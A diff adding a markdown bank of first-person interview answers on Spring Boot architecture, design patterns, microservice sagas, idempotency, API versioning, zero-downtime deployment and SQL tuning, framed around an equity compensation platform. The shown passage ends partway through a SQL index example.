@@ -1,0 +1,2981 @@
+# Project Interview Answers: 135 answers, groups in order: Architecture and patterns, Microservices, Versioning and deployment, Database, Messaging, Azure and CI/CD, Performance and security, Role and teamwork, Spring Security, JWT workflow, Token management, Roles and permissions, Security scenarios.
+# Names, employers, clients and figures of real projects are left out on purpose: the site is public.
+
+@1
+
+? Explain your project architecture. Is it monolithic, layered, clean architecture, or microservices? Why did your team choose it?
+
+My most recent project is an equity compensation platform. It is **not a pure microservices system, it is a mix**. The older screens and workflows run on Struts, the newer capabilities are Spring Boot microservices exposed through REST APIs, and the front end includes React. There are two portals on top of it, Admin and Participant.
+
+Inside a service I keep a **layered structure**: controller, service, repository, database. Controllers only validate and map the request. Business rules such as vesting, dividend and tax logic stay in the service layer, and only repositories talk to the database.
+
+![The equity compensation platform, simplified](img/pa-01.jpg)
+
+The reason this mix makes sense is risk. A platform that calculates awards and tax cannot be rewritten in one go. Keeping Struts running while new modules are built as Spring Boot services lets the team modernise one area at a time.
+
+| Style | When I would choose it | Main cost |
+| Monolith | Small team, one release cycle, simple domain | Everything scales and deploys together |
+| Layered | Standard business applications | Business logic can leak across layers |
+| Clean architecture | Complex rules that must not depend on a framework | More classes and mapping |
+| Microservices | Independent scaling, releases and team ownership | Network failures and distributed data |
+
+? Where and how did you implement the Singleton Design Pattern in your project? Explain a real-world scenario.
+
+Singleton means one shared instance for the whole application. In Spring I rarely write it by hand, because **every Spring bean is a singleton by default**. My service, repository and configuration classes are all single instances managed by the container.
+
+A real scenario is configuration that is costly to build and safe to share, for example tax rate settings used by the tax calculation. We load it once and every request reads the same object.
+
+```java
+@Component                       // one instance per Spring container
+public class TaxRateProvider {
+    private final Map<Integer, BigDecimal> rateByYear;   // never changed after construction
+
+    public TaxRateProvider(TaxRateRepository repo) {
+        this.rateByYear = Map.copyOf(repo.loadRates());
+    }
+    public BigDecimal rateFor(int year) { return rateByYear.get(year); }
+}
+```
+
+The important point is **thread safety**. One object serves many requests at the same time, so a singleton must not hold request data in its fields. If I had to write one without Spring, I would use an enum, because the JVM guarantees a single instance even with serialization and reflection.
+
+**Good to know:** If they push further: a Spring singleton is one per container, not one per JVM. With four pods running, there are four instances, so a singleton can never act as a cluster-wide lock.
+
+? Where did you use the Factory Design Pattern? Why was it required?
+
+I use a factory when the caller knows **what** it needs but should not decide **which class** does the work. Report generation is the clearest example in my domain. The platform produces different tax reports, and each has its own data and layout.
+
+Without a factory, the scheduler would carry a long if-else and would change every time a report is added. With Spring, the factory can be a map that the container fills for me:
+
+```java
+public interface ReportGenerator {
+    ReportType type();
+    byte[] generate(ReportRequest request);
+}
+
+@Component
+public class ReportGeneratorFactory {
+    private final Map<ReportType, ReportGenerator> byType;
+
+    public ReportGeneratorFactory(List<ReportGenerator> generators) {
+        this.byType = generators.stream()
+            .collect(Collectors.toMap(ReportGenerator::type, Function.identity()));
+    }
+    public ReportGenerator get(ReportType type) {
+        return Optional.ofNullable(byType.get(type))
+            .orElseThrow(() -> new IllegalArgumentException("No generator for " + type));
+    }
+}
+```
+
+Adding a new report now means adding one class. Nothing that already works is touched, which is the open/closed principle in practice.
+
+? Explain how you implemented the Repository Pattern. What problem did it solve?
+
+The repository pattern puts all data access behind an interface, so business code asks for "grants for this participant" and does not know about SQL, sessions or connections. In Spring Boot I use **Spring Data JPA**, where I declare the interface and Spring creates the implementation.
+
+```java
+public interface GrantRepository extends JpaRepository<Grant, Long> {
+
+    List<Grant> findByParticipantIdAndStatus(Long participantId, GrantStatus status);
+
+    @Query("select g from Grant g join fetch g.vestingEvents where g.id = :id")
+    Optional<Grant> findWithVesting(@Param("id") Long id);
+}
+```
+
+It solves three problems:
+- **Duplication.** The same query is not copied into several services.
+- **Testing.** I can mock the repository with Mockito and test vesting rules without a database.
+- **Change.** If a query is slow, I tune it in one place and no business code changes.
+
+One caution: I do not put business rules in the repository, and I do not hide a complex report behind ten small repository calls. For heavy reports I write one dedicated query.
+
+? Where did you use the Unit of Work Pattern? Explain with a database transaction scenario.
+
+Unit of Work means a group of changes is tracked together and **committed or rolled back as one**. In Java I do not write this class myself. The JPA **persistence context** is the unit of work, and `@Transactional` marks where it starts and ends. In .NET, the `DbContext` with `SaveChanges()` plays the same role.
+
+Take award processing. Releasing an award touches three tables: the award status, the participant's share balance and the audit entry. If the balance update fails after the status is changed, the participant sees a released award with no shares.
+
+```java
+@Transactional
+public void releaseAward(Long awardId) {
+    Award award = awardRepo.findById(awardId).orElseThrow();
+    award.markReleased();                                        // 1. status
+    balanceRepo.credit(award.getParticipantId(), award.getShares()); // 2. balance
+    auditRepo.save(AuditEntry.released(award));                  // 3. audit
+}   // all three commit here, or none of them do
+```
+
+| Step fails | Without a unit of work | With a unit of work |
+| Balance update | Award released, no shares credited | Everything rolled back |
+| Audit insert | Money moved with no trail | Everything rolled back |
+
+**Good to know:** Two traps they like to ask about. By default Spring rolls back only on unchecked exceptions, so I set rollbackFor when a checked exception must undo the work. And calling a @Transactional method from the same class bypasses the proxy, so no transaction starts.
+
+? Did you implement the Strategy Design Pattern? Explain a scenario where you needed multiple business rules.
+
+Strategy fits whenever **the same step has several interchangeable rules**. Vesting on an equity platform is exactly that. There are rules based on employee tenure, vesting schedules and performance criteria. The step is always "how many shares vest on this date", but the formula changes per grant.
+
+![One vesting step, several interchangeable rules](img/pa-02.jpg)
+
+```java
+public interface VestingRule {
+    boolean supports(VestingType type);
+    BigDecimal vestedShares(Grant grant, LocalDate asOf);
+}
+
+@Service
+public class VestingService {
+    private final List<VestingRule> rules;
+    public VestingService(List<VestingRule> rules) { this.rules = rules; }
+
+    public BigDecimal vested(Grant grant, LocalDate asOf) {
+        return rules.stream().filter(r -> r.supports(grant.getVestingType()))
+            .findFirst().orElseThrow().vestedShares(grant, asOf);
+    }
+}
+```
+
+Each rule is a small class with its own unit tests, so a change to the performance rule cannot break the tenure rule.
+
+**Strategy versus factory:** a factory decides which object to create. A strategy decides which behaviour to run. They often work together.
+
+? Where did you use the Decorator Design Pattern in your project?
+
+A decorator **wraps an object to add behaviour without changing its class**, and it keeps the same interface. I use it for concerns such as caching, logging and timing.
+
+```java
+public class CachingRateClient implements ExchangeRateClient {
+    private final ExchangeRateClient delegate;          // the real client
+    private final Map<String, BigDecimal> cache = new ConcurrentHashMap<>();
+
+    public CachingRateClient(ExchangeRateClient delegate) { this.delegate = delegate; }
+
+    @Override
+    public BigDecimal rate(String currency) {
+        return cache.computeIfAbsent(currency, delegate::rate);
+    }
+}
+```
+
+The calling code still sees an `ExchangeRateClient` and does not know a cache exists.
+
+Every Spring developer uses this idea daily, even without writing it. `@Transactional`, `@Cacheable` and `@PreAuthorize` all work by wrapping my bean in a **proxy** that adds behaviour around the method. The servlet `HttpServletRequestWrapper` and Java's `BufferedInputStream` are classic decorators too.
+
+**Good to know:** Decorator, proxy and adapter look alike. A decorator adds behaviour, a proxy controls access, and an adapter changes the interface.
+
+? Explain how you implemented Dependency Injection. What were the differences between Singleton, Scoped, and Transient lifetimes in your application?
+
+Dependency injection means a class declares what it needs and the container supplies it. I always use **constructor injection**. The fields can be final, a missing dependency fails at startup and not at midnight, and in a unit test I simply pass a mock.
+
+The lifetimes named in the question are the .NET ones. I work in Spring, and they map like this:
+
+| .NET lifetime | Spring scope | Instance created | I would use it for |
+| Singleton | `singleton` (default) | Once per container | Stateless services, configuration, clients |
+| Scoped | `request` | Once per HTTP request | Current user, correlation ID |
+| Transient | `prototype` | Every time it is asked for | Stateful helpers such as a file builder |
+
+The classic bug is the same on both sides: **a short-lived object injected into a singleton**. The singleton keeps the first instance forever. In .NET this is called a captive dependency. In Spring, a prototype bean inside a singleton silently behaves like a singleton. I fix it with a scoped proxy or an `ObjectProvider` that fetches a fresh one on each call.
+
+One difference is worth knowing. An EF Core `DbContext` is normally scoped, one per request. In Spring the repository is a singleton, and the injected `EntityManager` is a proxy that finds the right one for the current transaction.
+
+? Did you use CQRS in your project? Explain how you separated read and write operations.
+
+CQRS separates the **command side**, which changes data, from the **query side**, which only reads. They have different needs. Writes need validation and transactions. Reads need speed and joined data.
+
+![CQRS with a separate read model](img/pa-03.jpg)
+
+It can be applied at three levels:
+1. **Separate classes, same database.** A `GrantCommandService` and a `GrantQueryService`. Cheap, and usually enough.
+2. **Same database, different path.** Writes go through JPA entities. Reads use a projection or a plain SQL view.
+3. **Separate read store.** Events update a read copy. This gives the most speed, but the read side is slightly behind.
+
+Reporting is where this pays off in my work. I optimised scheduled reports and exports, and a report should never load full entities or compete with award processing for the same rows. For a report I would use a read-only transaction and a projection that selects only the needed columns.
+
+I would not use the third level by default. Showing stale data to a user who has just saved something is a real problem, so it needs a business reason.
+
+? Explain how you implemented the Mediator Pattern using MediatR. What benefits did it provide?
+
+MediatR is a .NET library. In a Java project I explain the pattern instead. The controller does not call a service directly. It sends a request object to a mediator, and the mediator finds the one handler for it.
+
+```csharp
+public record ReleaseAward(long AwardId) : IRequest<Unit>;
+
+public class ReleaseAwardHandler : IRequestHandler<ReleaseAward, Unit> {
+    public async Task<Unit> Handle(ReleaseAward cmd, CancellationToken ct) {
+        // validate, update, save
+        return Unit.Value;
+    }
+}
+// controller:  await _mediator.Send(new ReleaseAward(id), ct);
+```
+
+| Benefit | Why it helps |
+| Thin controllers | They only translate HTTP into a request object |
+| One handler per use case | Easy to find, easy to test |
+| Pipeline behaviours | Validation, logging and transactions in one place for all handlers |
+
+The cost is indirection. You cannot click straight from the controller to the logic, and for a small application it is unnecessary.
+
+**In Java:** The closest built-in equivalent is Spring's ApplicationEventPublisher with @EventListener, or @TransactionalEventListener when the handler must wait for the commit. That matches MediatR notifications (one to many). For one request and one handler, Java teams use a small command bus or Axon Framework.
+
+**Good to know:** MediatR has been commercially licensed since version 13 in July 2025. Smaller companies can still use a free community edition. Mentioning this shows you follow the ecosystem.
+
+@2
+
+? Explain your microservices architecture. How many microservices did your project contain, and what was the responsibility of each?
+
+On the equity platform, the work splits naturally into business areas. I would describe the responsibilities like this:
+
+| Area | Responsibility |
+| Grants and awards | Create grants, allocate them, process awards |
+| Vesting | Apply tenure, schedule and performance rules |
+| Dividends | Calculate and manage dividends on holdings |
+| Tax reporting | Tax calculation and the yearly tax reports |
+| Reports and exports | Scheduled reports and data extracts |
+| Access control | Authentication, roles, admin and participant access |
+
+I designed and integrated the REST APIs and Spring Boot services in this landscape, and led code reviews on them. Services call each other over REST, and long-running work such as reports runs on a schedule in the background so it does not block a user.
+
+The part interviewers usually probe is ownership. The rule I follow is that **one service owns one piece of data**. If the reporting service needs vesting data, it asks for it or receives it. It does not update vesting tables.
+
+? How did you identify and divide business functionalities into separate microservices?
+
+I start from **business capabilities, not from tables or screens**. In domain-driven design terms, I look for bounded contexts. I ask five questions:
+1. Does this area have its own language and rules? Vesting and tax clearly do.
+2. Does it change for its own reasons? Tax rules change every year. Vesting rules change per client.
+3. Does it need to scale differently? Report generation is heavy at period end and quiet otherwise.
+4. Can one team own it end to end?
+5. Can it own its data without constant joins to others?
+
+If two parts always change together or need one transaction, I keep them **in the same service**. Splitting those creates a distributed monolith, which has the costs of both styles.
+
+When the starting point is an existing monolith, I use the **strangler approach**. Put a routing layer in front, move one low-risk capability out, send its traffic to the new service, then repeat. Reporting is a good first candidate because it mostly reads.
+
+? Explain where and how you implemented the Saga Design Pattern in your project.
+
+A saga breaks one business transaction into a series of **local transactions**, one per service. If a step fails, the earlier steps are undone by **compensating actions**. There is no global lock and no two-phase commit.
+
+In my domain, the natural candidate is award release, because it crosses award, tax and payment or settlement responsibilities. I would build it as an orchestrated saga: the award service keeps a saga record with a state, and moves it forward as each step reports back.
+
+| Step | Action | Compensation |
+| 1 | Reserve the shares | Release the reservation |
+| 2 | Calculate and record tax | Reverse the tax entry |
+| 3 | Send settlement instruction | Cancel or reverse the instruction |
+| 4 | Mark award released | Mark award failed, notify admin |
+
+Three rules make it reliable. The state is saved in the database so a restart can resume it. Every step and every compensation is idempotent. And steps that cannot be undone, such as an email or an external payment, go last.
+
+? Explain a real-world scenario where a Saga was required to maintain consistency across multiple microservices.
+
+Take the release of a vested award. The award service marks the shares, the tax service records the withholding, and the settlement service instructs a broker. These are three services with three databases, so one `@Transactional` cannot cover them.
+
+Now suppose the settlement call is rejected because the participant's account details are invalid. Without a saga, the shares are gone from the award, the tax is recorded, and the participant received nothing. At tax reporting time the figures would be wrong.
+
+![Award release: settlement fails and the earlier steps are compensated](img/pa-04.jpg)
+
+With the saga, the orchestrator sees the failure and runs the compensations in reverse order. The tax entry is reversed, the reservation is released, and the award goes to a failed state that an administrator can correct and retry.
+
+Note that compensation is **not a rollback**. The original tax entry stays, and a reversing entry is added. In financial systems you want that history.
+
+? How did you implement choreography-based Saga versus orchestration-based Saga?
+
+In **choreography**, there is no central controller. Each service listens for an event, does its work and publishes the next event. In **orchestration**, one component tells each service what to do and tracks the state.
+
+![Choreography: each service reacts to the previous event](img/pa-05.jpg)
+
+| Point | Choreography | Orchestration |
+| Control | Spread across the services | In one place |
+| Coupling | Services know only events | The orchestrator knows every service |
+| Seeing the current state | Hard, needs tracing | Easy, read the saga table |
+| Best for | 2 or 3 simple steps | Many steps, branches, compensation |
+| Main risk | Hidden cyclic flows | Too much logic in the orchestrator |
+
+**With Kafka and Spring Boot**, choreography is a `@KafkaListener` in each service that does a local transaction and publishes the next event. Orchestration is a saga table plus command and reply topics, or a workflow engine such as Camunda or Temporal.
+
+For award processing I would choose orchestration. In a financial flow, someone will ask "where is this award stuck?", and I want to answer that with one query.
+
+? How did you handle distributed transactions across multiple microservices?
+
+My first answer is to **avoid them**. If two pieces of data must always be consistent, they probably belong in one service and one local transaction. When that is not possible, I choose by how much inconsistency the business can accept.
+
+| Approach | Consistency | When I use it |
+| Local transaction | Immediate | Data is in one service |
+| Outbox and events | Eventual | Other services only need to be informed |
+| Saga | Eventual, with compensation | Several services must all succeed or be undone |
+| Two-phase commit (XA) | Immediate | Rarely. It holds locks and blocks if the coordinator fails |
+
+I also add a **reconciliation job**. For financial data I would not trust events alone. A scheduled comparison of award totals against tax and settlement totals catches whatever slipped through. I treat it as part of the design, not as an extra.
+
+? How did you communicate between microservices: REST API, gRPC, or message brokers? Why?
+
+On the equity platform the services I designed communicate through **REST APIs**. I choose between the options by asking one question: does the caller need the answer now?
+
+| Option | Use it when | Strength | Weakness |
+| REST | Portal calls, simple service calls | Universal, easy to debug | Text payload, caller waits |
+| gRPC | High-volume internal calls | Fast binary format, strict contract | Harder to call from a browser |
+| Message broker | Work can happen later, several consumers | Services do not need to be up together | Eventual consistency, more to operate |
+
+Three examples from my domain:
+- A participant opens the portal and wants the vested balance. That is a **REST** call.
+- An award is released and tax, notification and reporting all need to know. That is an **event**.
+- A calculation service is called thousands of times inside a batch. That is where I would consider **gRPC**.
+
+? How did you handle failures when one microservice was unavailable?
+
+I assume every remote call will fail one day, so I protect it in layers using **Resilience4j** in Spring Boot.
+
+![Circuit breaker states](img/pa-06.jpg)
+
+1. **Timeout.** Without it, a slow service holds my threads until I am down too. This is the most important one.
+2. **Retry** with increasing delay, only for temporary errors and only for idempotent calls.
+3. **Circuit breaker.** After too many failures, stop calling for a while and fail fast.
+4. **Bulkhead.** Limit concurrent calls so one bad dependency cannot use every thread.
+5. **Fallback.** Return cached data, a partial page, or queue the work.
+
+```java
+@CircuitBreaker(name = "tax", fallbackMethod = "taxUnavailable")
+@Retry(name = "tax")
+public TaxResult calculate(TaxRequest request) {
+    return taxClient.calculate(request);
+}
+
+TaxResult taxUnavailable(TaxRequest request, Exception ex) {
+    pendingTaxRepo.save(PendingTax.from(request));   // finish it later
+    return TaxResult.pending();
+}
+```
+
+The fallback must be honest. For tax I would never return a guessed or zero value. I show "calculation pending" and complete it when the service is back.
+
+? How did you prevent duplicate message processing in your microservices?
+
+Most brokers give **at-least-once delivery**, so a duplicate is normal, not an error. If a consumer processes a message and crashes before confirming it, the broker sends it again. So I make the consumer able to recognise a message it has already handled.
+
+![An idempotent consumer](img/pa-07.jpg)
+
+The key detail is that the "processed" record and the business change are saved **in the same database transaction**. If I save them separately, a crash in between brings the problem back.
+
+```java
+@KafkaListener(topics = "award-released", groupId = "tax-service")
+@Transactional
+public void onAwardReleased(AwardReleased event) {
+    int inserted = processedRepo.insertIfAbsent(event.eventId());  // unique key on event_id
+    if (inserted == 0) return;                                    // duplicate, ignore
+    taxService.recordWithholding(event);
+}
+```
+
+I rely on a **unique constraint**, not on "select first, then insert". Two consumers could both select, find nothing, and both insert.
+
+? How did you implement idempotency in your APIs and message consumers?
+
+Idempotent means that doing the same request twice has **the same effect as doing it once**. GET, PUT and DELETE are defined to be idempotent. POST is not, and that is where double payments come from.
+
+For a POST API, the client sends an `Idempotency-Key` header, a unique value for that one user action:
+1. The server tries to insert the key in a table with a unique constraint.
+2. If it is new, the server processes the request and stores the response with the key.
+3. If it already exists and is finished, the server returns the **stored response**.
+4. If it exists but is still in progress, the server returns 409 so the client waits.
+5. If the same key arrives with a different body, the server rejects it.
+
+| Where | Technique |
+| API | Idempotency key with the stored response |
+| Consumer | Event ID in a processed table |
+| Database | Unique business key, for example award ID plus release date |
+| Update | State check, for example `where status = 'PENDING'` |
+
+The database constraint is my last line of defence. Even if the application code has a bug, the same award cannot be released twice.
+
+? How did you manage service discovery in your microservices architecture?
+
+Service instances come and go, and their IP addresses change, so a caller should use a **name**, never an address. There are two main ways.
+
+| Approach | How it works | Example |
+| Client-side discovery | Services register themselves, and the caller picks an instance | Eureka with Spring Cloud LoadBalancer |
+| Platform discovery | The platform gives a stable DNS name and balances the traffic | Kubernetes Service, AWS ECS service discovery |
+
+With Eureka, each service registers at startup and sends heartbeats. The caller asks for `http://tax-service` and the load balancer picks a healthy instance. In Kubernetes, the Service name works as DNS and readiness checks remove unhealthy pods automatically.
+
+If the platform is already Kubernetes, I would **not add Eureka**. It duplicates something the platform does and becomes one more thing to run.
+
+? How did you implement an API Gateway? What responsibilities did it handle?
+
+A gateway is the **single entry point** for all clients. The browser knows one address, and the gateway decides which service handles the request. In the Spring world I would use **Spring Cloud Gateway**. On AWS it would be Amazon API Gateway or a load balancer.
+
+![What the gateway does before a request reaches a service](img/pa-08.jpg)
+
+| Belongs in the gateway | Does not belong in the gateway |
+| Routing and TLS | Business rules |
+| Checking the token | Checking who owns a specific record |
+| Rate limiting, CORS | Combining data with complex logic |
+| Correlation ID, access logs | Database access |
+
+```yaml
+spring:
+  cloud:
+    gateway:
+      server:
+        webmvc:
+          routes:
+            - id: grants
+              uri: http://grant-service:8080
+              predicates:
+                - Path=/api/grants/**
+```
+
+Two warnings I always give. The gateway is a single point of failure, so it runs as several instances. And services still check authorization themselves, because a request may reach them without passing the gateway.
+
+? How did you handle authentication and authorization between microservices?
+
+There are two separate questions: **which user** is this for, and **which service** is calling.
+
+| Need | Technique |
+| Pass the user along | Forward the user's JWT, or exchange it for a narrower token |
+| Prove which service is calling | OAuth 2.0 client credentials: the service gets its own token |
+| Protect the connection | TLS, or mutual TLS where both sides show a certificate |
+
+On the platform I implemented API authentication, authorization and role-based access. The flow I follow is that the user logs in and gets a JWT, every service validates its signature, and then applies its own role checks. For a scheduled job there is no user, so the job uses client credentials with only the scopes it needs.
+
+The principle is **zero trust**: being inside the network is not proof of anything. The tax service checks the token even when the call comes from our own award service.
+
+? How did you implement centralized logging and distributed tracing?
+
+In a monolith I read one log file. With many services, one click may touch five of them, so I need three things: a **shared ID**, **one place for logs**, and **timing per step**.
+
+![One trace ID across services, logs and traces](img/pa-09.jpg)
+
+1. The first service creates a trace ID and passes it in the standard `traceparent` header.
+2. Each service writes the ID in every log line, in JSON format.
+3. Logs are shipped to a central store such as ELK, CloudWatch or Loki.
+4. Traces go to a tool such as Zipkin, Jaeger or Tempo.
+
+In Spring Boot 3 and later, **Micrometer Tracing** does the ID propagation. In older versions this was Spring Cloud Sleuth. For Kafka, the ID travels in the message headers.
+
+When a user reports an error, I ask for the ID shown on the screen, search it once, and see the full story in order.
+
+I am strict on one thing: **no passwords, tokens or personal financial data in logs**. On an equity platform that matters as much as the logging itself.
+
+? How did you manage configuration across different microservices and environments?
+
+The rule is **build once, configure per environment**. The same artifact goes to QA and production. Only the configuration changes, and it comes from outside.
+
+| Kind of setting | Where I keep it |
+| Defaults | `application.yml` in the code |
+| Per environment | `application-qa.yml`, environment variables or a ConfigMap |
+| Shared by many services | Spring Cloud Config or AWS Parameter Store |
+| Secrets | AWS Secrets Manager or Vault, never in Git |
+| Switches for features | Feature flags |
+
+In Spring Boot I bind settings to a typed class with `@ConfigurationProperties` and `@Validated`. If a required value is missing, **the application refuses to start**. I prefer a failed deployment to a failure on the first customer request.
+
+Configuration changes go through Git and review like code. Many production incidents are configuration changes, not code changes.
+
+@3
+
+? How did you perform versioning of microservices in your project?
+
+I separate three versions that people often mix up:
+
+| What | How it is versioned | Example |
+| The build artifact | Semantic version plus the commit | `tax-service:2.4.1-ab12cd` |
+| The API | Major version only | `/api/v2/tax` |
+| The database schema | Migration number | `V37__add_tax_year.sql` |
+
+For the artifact I follow **semantic versioning**. Major means something breaks, minor adds a feature, patch fixes a bug. The Docker image carries that tag, and I never deploy `latest`, because then I cannot tell what is running or roll back to it.
+
+The API version changes much more slowly. A service can be released fifty times and still be `v1`, as long as its contract does not break. That is the goal: **deploy often, break rarely**.
+
+? Did you use URL-based, header-based, or query-string-based API versioning? Why?
+
+I prefer **URL-based** versioning, such as `/api/v1/grants`. It is visible in logs, easy to test in a browser or Postman, and simple to route in a gateway.
+
+| Type | Example | Good | Bad |
+| URL | `/api/v2/grants` | Clear, cacheable, easy to route | The URL changes for the same resource |
+| Header | `X-API-Version: 2` | Clean URL | Invisible, easy to forget |
+| Query string | `/grants?version=2` | Simple to add | Easy to leave out, mixes with filters |
+| Media type | `Accept: application/vnd.app.v2+json` | Purest REST style | Awkward for consumers |
+
+For an API used by many teams or by partners, clarity matters more than purity. When someone reports a problem, I can see the version directly in the access log.
+
+Whatever we pick, the important part is to use **one style everywhere** and to have a written date for retiring the old version.
+
+? How did you maintain backward compatibility when changing an existing API?
+
+I treat a published API as a **contract**. The rule is: add, never remove or change the meaning.
+
+| Safe change | Breaking change |
+| Add an optional request field | Add a required request field |
+| Add a response field | Remove or rename a response field |
+| Add a new endpoint | Change a data type or a date format |
+| Relax a validation | Make a validation stricter |
+| Fix internal logic | Change what a status or code means |
+
+When I need to rename a field, I do it in steps. I return both the old and the new field, mark the old one as deprecated, watch who still uses it, and remove it only when nobody does.
+
+On the consumer side, clients should **ignore unknown fields**. Spring Boot's JSON setup already does that by default. This is called the tolerant reader.
+
+To stop accidents, I add **contract tests** with Pact or Spring Cloud Contract, so a breaking change fails the build and not the other team's release.
+
+? What happened when one microservice was upgraded but its dependent microservices were still using the old version?
+
+In a healthy system, **nothing should happen**. During any rolling deployment, old and new versions run side by side for some minutes, so every change must work with the previous version.
+
+If the change was breaking, the caller sees 400 errors, missing fields as null, or JSON parsing failures. The dangerous case is the silent one: the call succeeds but a value has a new meaning.
+
+How I would handle it:
+1. **First, stop the damage.** Roll back the upgraded service. Do not hurry the other teams into upgrading.
+2. **Then make it compatible.** Bring the change back as an addition, or run v1 and v2 together.
+3. **Move the consumers** one at a time, watching the usage of v1.
+4. **Retire v1** when traffic reaches zero.
+
+The order for a safe change is **provider first, consumer second** when adding something, and **consumer first, provider second** when removing something.
+
+? How did you implement zero-downtime deployment?
+
+Zero downtime means users never see an error while we release. It needs four things to work together:
+
+| Need | How |
+| More than one instance | Rolling update replaces them one by one |
+| Only healthy instances get traffic | Readiness check, in Spring Boot `/actuator/health/readiness` |
+| Running requests can finish | Graceful shutdown with `server.shutdown=graceful` |
+| Old and new code can share the database | Backward-compatible migrations |
+
+The order for each instance is: start the new one, wait until it reports ready, send it traffic, stop sending traffic to an old one, let it finish its requests, then stop it.
+
+The **database step is where most teams fail**. If the new version renames a column, the old instances still running will break immediately. So I use the expand and contract approach, which is Question 32.
+
+Sessions matter too. If a user's session lives in one server's memory, stopping that server logs them out. Stateless JWT authentication or a shared session store such as Redis solves that.
+
+? Explain Blue-Green Deployment and Canary Deployment. Did you use either in your project?
+
+Both reduce the risk of a release, but in different ways.
+
+![Blue-green switches everyone at once, canary moves traffic in steps](img/pa-10.jpg)
+
+| Point | Blue-green | Canary |
+| Traffic | Moved all at once | 5%, then 25%, then 100% |
+| Rollback | Switch back in seconds | Send the small share back |
+| Who is affected by a bug | Everyone, briefly | Only the small share |
+| Cost | Two full environments | Little extra capacity |
+| Needs | A traffic switch | Good metrics to compare versions |
+
+For an internal admin portal with planned releases, **blue-green** is simple and safe. For a high-traffic public service, **canary** is better because real users reveal problems that testing misses.
+
+With either one, both versions use the same database, so schema changes must still be compatible.
+
+? How did you manage database schema changes during microservice deployments?
+
+Every schema change is a **versioned script in Git**, run by Flyway or Liquibase, never typed by hand in production. For changes that would break the running version, I use **expand and contract**.
+
+![Renaming a column safely over several releases](img/pa-11.jpg)
+
+For example, to rename `emp_no` to `participant_no`:
+1. **Expand:** add the new column. The old code does not notice.
+2. **Write both:** the new code writes both columns and still reads the old one.
+3. **Backfill:** copy the old values in small batches, not in one huge update.
+4. **Switch:** read from the new column.
+5. **Contract:** drop the old column in a later release, once a rollback is no longer needed.
+
+At every step, the previous application version still works, so a code rollback is always possible.
+
+On a large table I also check whether the change locks it. In Oracle I would build an index with the `ONLINE` option so users can keep working.
+
+? How did you roll back a failed microservice deployment?
+
+The first rule is **restore service first, investigate second**.
+1. **Detect.** Watch error rate, response time and key business actions for the first 30 minutes.
+2. **Decide fast.** If a limit agreed before the release is crossed, roll back. No debate.
+3. **Roll back.** Redeploy the previous image tag. In Kubernetes that is `kubectl rollout undo deployment/tax-service`.
+4. **Verify** with a short smoke test.
+5. **Find the cause** afterwards, with logs and in a lower environment.
+
+| What failed | Rollback |
+| Code | Previous image |
+| Configuration | Revert the Git commit |
+| New feature only | Turn off the feature flag |
+| Database | Usually fix forward, because reversing can lose new data |
+
+The database row is the reason I insist on compatible migrations. If the schema still supports the old version, rolling back the code is safe.
+
+As a technical lead I coordinated release planning, deployment readiness and production issue resolution, so a tested rollback step is something I expect in every release checklist.
+
+? How did you manage different versions of shared NuGet packages?
+
+NuGet is the .NET package manager. With **Maven** the problem is identical: twelve services sharing libraries, each slowly drifting to a different version.
+
+| Goal | .NET and NuGet | Java and Maven |
+| One place for versions | Central Package Management, `Directory.Packages.props` | Parent POM or a BOM in `dependencyManagement` |
+| Private packages | Azure Artifacts, GitHub Packages | Nexus, Artifactory, GitHub Packages |
+| Automatic updates | Dependabot, Renovate | Dependabot, Renovate |
+| See conflicts | `dotnet nuget why` | `mvn dependency:tree` |
+
+```xml
+<dependencyManagement>
+  <dependencies>
+    <dependency>
+      <groupId>com.example.equity</groupId>
+      <artifactId>platform-bom</artifactId>
+      <version>3.2.0</version>
+      <type>pom</type>
+      <scope>import</scope>
+    </dependency>
+  </dependencies>
+</dependencyManagement>
+```
+
+My rules are semantic versioning, never overwriting a published version, and letting each service upgrade in its own time.
+
+I also keep shared libraries **small and technical**: logging, security, error format. If business entities go into a shared library, every service must be released together and we have lost the benefit of microservices.
+
+? How did you handle breaking changes in event contracts between microservices?
+
+Events are harder than APIs, because the producer often **does not know who is listening**, and old messages may stay in the topic for days. So I avoid breaking changes wherever I can.
+
+| Change | What I do |
+| Add an optional field | Just add it, consumers ignore what they do not know |
+| Rename or remove a field | Send both for a period, then remove |
+| Change the meaning | Create a new event, `AwardReleasedV2`, on its own topic |
+
+For the breaking case:
+1. The producer publishes **both** the old and the new event.
+2. Each consumer moves to the new one at its own pace.
+3. When no group reads the old topic, the producer stops sending it.
+
+With Kafka, a **schema registry** with Avro, Protobuf or JSON Schema enforces this. In backward-compatible mode it rejects an incompatible schema when it is registered, so the mistake is caught before a bad message is sent.
+
+Every event also carries an event ID, a type, a version and a timestamp in a common envelope, so a consumer can decide what to do before reading the body.
+
+@4
+
+? Explain your database architecture. Did each microservice have its own database?
+
+I use general terms here and point out where **Oracle** and **SQL Server** differ.
+
+The target for microservices is **one database per service**. No other service touches its tables, so it can change its schema freely. In practice there are steps between a shared database and full separation:
+
+| Level | What it means | When it is acceptable |
+| Shared tables | Services read and write the same tables | Only during a migration |
+| Schema per service | Same server, separate schemas and users | Good, low-cost middle step |
+| Database per service | Fully separate | When teams and load really differ |
+
+In a platform that mixes Struts modules and newer services, a shared database is common at first. Then I enforce ownership with separate schemas and database users, so a service physically **cannot** update another service's tables.
+
+The price of separation is that joins across services disappear. I handle that with an API call, a small local copy kept up to date by events, or a dedicated reporting store.
+
+? How did you identify and optimize slow SQL queries?
+
+I follow the same steps each time, and I never start by adding an index.
+
+![How I work through a slow query](img/pa-12.jpg)
+
+1. **Find it.** In Oracle I use an AWR report or `V$SQL`. In SQL Server it is Query Store. In the application, slow query logs.
+2. **Read the actual execution plan.** I look for full scans on big tables, wrong row estimates and expensive sorts.
+3. **Fix the cause.** Usually it is one of the items in the table below.
+4. **Measure again** with production-like data.
+
+| Problem | Fix |
+| `WHERE TRUNC(award_date) = :d` | Use a range, so the index on `award_date` works |
+| `SELECT *` | Select only the needed columns |
+| Same query run in a loop | One join or one `IN` query |
+| Wrong row estimates | Refresh statistics |
+| Text column compared to a number | Match the data types |
+
+I have done this kind of SQL analysis and tuning on Oracle for banking workflows, and for scheduled reports and exports. Give your own number here: the time before and the time after.
+
+? Explain how you used indexes to improve query performance.
+
+An index is like the index of a book. The database goes straight to the rows instead of reading every page. I create indexes from **real queries**, not by guessing.
+
+Say the admin portal lists one client's awards by status, newest first:
+
+```sql
+SELECT award_id, participant_id, shares, award_date
+FROM   award
+WHERE  client_id = :client AND status = :status
+ORDER  BY award_date DESC;
+
+CREATE INDEX ix_award_client_status_date
